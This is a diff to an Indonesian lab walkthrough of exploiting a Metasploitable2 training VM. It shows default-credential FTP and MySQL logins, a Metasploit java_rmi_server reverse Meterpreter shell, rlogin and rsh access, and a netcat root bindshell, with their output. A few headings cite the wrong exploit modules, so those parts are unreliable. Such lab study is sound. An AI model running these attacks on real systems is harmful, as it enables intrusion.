@@ -316,10 +316,86 @@ _root_
 
 ***
 
-### Exploitasi Port 2049 - NFS_ACL
+### Access Port 2121 - ProFTPD
+
+**telnet 192.168.100.39 2121**
+
+_Trying 192.168.100.39..._
+
+_Connected to 192.168.100.39._
+
+_Escape character is '^]'._
+
+_220 ProFTPD 1.3.1 Server (Debian) [::ffff:192.168.100.39]_
+
+_USER msfadmin_
+
+_331 Password required for msfadmin_
+
+_PASS msfadmin_
+
+_230 User msfadmin logged in_
+
+_PWD_
+
+_257 "/home/msfadmin" is the current directory_
 
 
 ***
+
+### Exploitasi Port 2049 - NFS_ACL
+
+***
+
+### Exploitasi Port 3306 - MYSQL
+
+passwordnya kosong
+
+**mysql -u root -h 192.168.100.39 -p**
+
+_Enter password:_
+
+_Welcome to the MariaDB monitor.  Commands end with ; or \g._
+
+_Your MySQL connection id is 10_
+
+_Server version: 5.0.51a-3ubuntu5 (Ubuntu)_
+
+_Copyright (c) 2000, 2018, Oracle, MariaDB Corporation Ab and others._
+
+_Type 'help;' or '\h' for help. Type '\c' to clear the current input statement._
+
+_MySQL [(none)]> show databases;_
+
+_+--------------------+_
+
+_| Database           |_
+
+_+--------------------+_
+
+_| information_schema |_
+
+_| dvwa               |_
+
+_| metasploit         |_
+
+_| mysql              |_
+
+_| owasp10            |_
+
+_| tikiwiki           |_
+
+_| tikiwiki195        |_
+
+_+--------------------+_
+
+_7 rows in set (0.001 sec)_
+
+_MySQL [(none)]>_
+
+***
+
+
 
 ### Exploitasi Port 5432 - POSTGRES
 
@@ -408,6 +484,56 @@ _[*] Auxiliary module execution completed_
 
 ***
 
+### Exploitasi Port 6667 - UNREAL IRCD
+
+**Menggunakan exploit dari metasploit exploit/multi/misc/java_rmi_server*
+
+
+***
+
+
+### Exploitasi Port 8080 - JAVA
+
+**Menggunakan exploit dari metasploit exploit/multi/misc/java_rmi_server*
+
+_[msf](Jobs:0 Agents:0) auxiliary(scanner/misc/java_rmi_server) >> use exploit/multi/misc/java_rmi_server_
+
+_[msf](Jobs:0 Agents:0) exploit(multi/misc/java_rmi_server) >> set rhosts 192.168.100.39_
+
+_[msf](Jobs:0 Agents:0) exploit(multi/misc/java_rmi_server) >> run_
+
+_[*] Started reverse TCP handler on 192.168.100.36:4444_
+
+_[*] 192.168.100.39:1099 - Using URL: http://192.168.100.36:8080/ZQ7owSoFQaWPSgV_
+
+_[*] 192.168.100.39:1099 - Server started._
+
+_[*] 192.168.100.39:1099 - Sending RMI Header..._
+
+_[*] 192.168.100.39:1099 - Sending RMI Call..._
+
+_[*] 192.168.100.39:1099 - Replied to request for payload JAR_
+
+_[*] Sending stage (58829 bytes) to 192.168.100.39_
+
+_[*] Meterpreter session 1 opened (192.168.100.36:4444 -> 192.168.100.39:49442) at 2024-09-11 14:01:01 +0000_
+
+_(Meterpreter 1)(/) > sysinfo_
+
+_Computer        : metasploitable_
+
+_OS              : Linux 2.6.24-16-server (i386)_
+
+_Architecture    : x86_
+
+_System Language : en_US_
+
+_Meterpreter     : java/linux_
+
+
+***
+
+
 ### Exploitasi Port 8081 - APACHE TOMCAT
 
 **Menggunakan exploit dari metasploit exploit/multi/http/tomcat_mgr_upload**
@@ -444,6 +570,113 @@ _(Meterpreter 8)(/) >_
 
 
 ***
+
+### Exploitasi Port 8787 - Exploiting Distributed Ruby Remote Code Execution
+
+**Menggunakan exploit dari metasploit exploit/multi/http/tomcat_mgr_upload**
+
+***
+
+
+### Remote Login Exploitation
+
+**rlogin -l msfadmin 192.168.100.39**
+
+_The authenticity of host '192.168.100.39 (192.168.100.39)' can't be established._
+
+_RSA key fingerprint is SHA256:BQHm5EoHX9GCiOLuVscegPXLQOsuPs+E9d/rrJB84rk._
+
+_Are you sure you want to continue connecting (yes/no/[fingerprint])? yes_
+
+_Warning: Permanently added '192.168.100.39' (RSA) to the list of known hosts._
+
+_msfadmin@192.168.100.39's password:_
+
+_Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686_
+
+_The programs included with the Ubuntu system are free software;_
+_the exact distribution terms for each program are described in the_
+_individual files in /usr/share/doc/*/copyright._
+
+_Ubuntu comes with ABSOLUTELY NO WARRANTY, to the extent permitted by_
+_applicable law._
+
+_To access official Ubuntu documentation, please visit:_
+
+_http://help.ubuntu.com/_
+
+_No mail._
+
+_Last login: Wed Sep 11 09:51:21 2024_
+
+_msfadmin@metasploitable:~$_
+
+**Menggunakan exploit dari metasploit auxiliary/scanner/rservices/rlogin_login**
+
+***
+
+### Remote Shell Exploitation
+
+**rsh -l msfadmin 192.168.100.39 ifconfig**
+
+_msfadmin@192.168.100.39's password:_
+
+_eth0     _
+
+ _Link encap:Ethernet  HWaddr 08:00:27:65:ba:a2_
+         
+ _inet addr:192.168.100.39  Bcast:192.168.100.255  Mask:255.255.255.0_
+         
+ _inet6 addr: fe80::a00:27ff:fe65:baa2/64 Scope:Link_
+         
+ _UP BROADCAST RUNNING MULTICAST  MTU:1500  Metric:1_
+       
+ _RX packets:1965 errors:0 dropped:0 overruns:0 frame:0_
+         
+ _TX packets:1717 errors:0 dropped:0 overruns:0 carrier:0_
+         
+ _collisions:0 txqueuelen:1000_
+        
+ _RX bytes:270197 (263.8 KB)  TX bytes:170859 (166.8 KB)_
+          
+ _Base address:0xd020 Memory:f0200000-f0220000_
+
+_lo       _
+
+ _Link encap:Local Loopback_
+         
+ _inet addr:127.0.0.1  Mask:255.0.0.0_
+         
+ _inet6 addr: ::1/128 Scope:Host_
+         
+ _UP LOOPBACK RUNNING  MTU:16436  Metric:1_
+         
+ _RX packets:217 errors:0 dropped:0 overruns:0 frame:0_
+         
+ _TX packets:217 errors:0 dropped:0 overruns:0 carrier:0_
+         
+ _collisions:0 txqueuelen:0_
+         
+ _RX bytes:79497 (77.6 KB)  TX bytes:79497 (77.6 KB)_
+
+***
+
+### Bindshell Exploitation
+
+**nc 192.168.100.39 1524**
+
+_root@metasploitable:/# whoami_
+
+_root_
+
+_root@metasploitable:/# uname -a_
+
+_Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux_
+
+***
+
+
+
 
 ### Conclusion
 Selamat, Anda telah berhasil memperoleh akses root ke mesin Metasploitable2 melalui berbagai teknik eksploitasi port. Panduan ini berfungsi sebagai panduan komprehensif untuk tujuan edukasi, yang menunjukkan pentingnya mengamankan sistem terhadap potensi kerentanan.
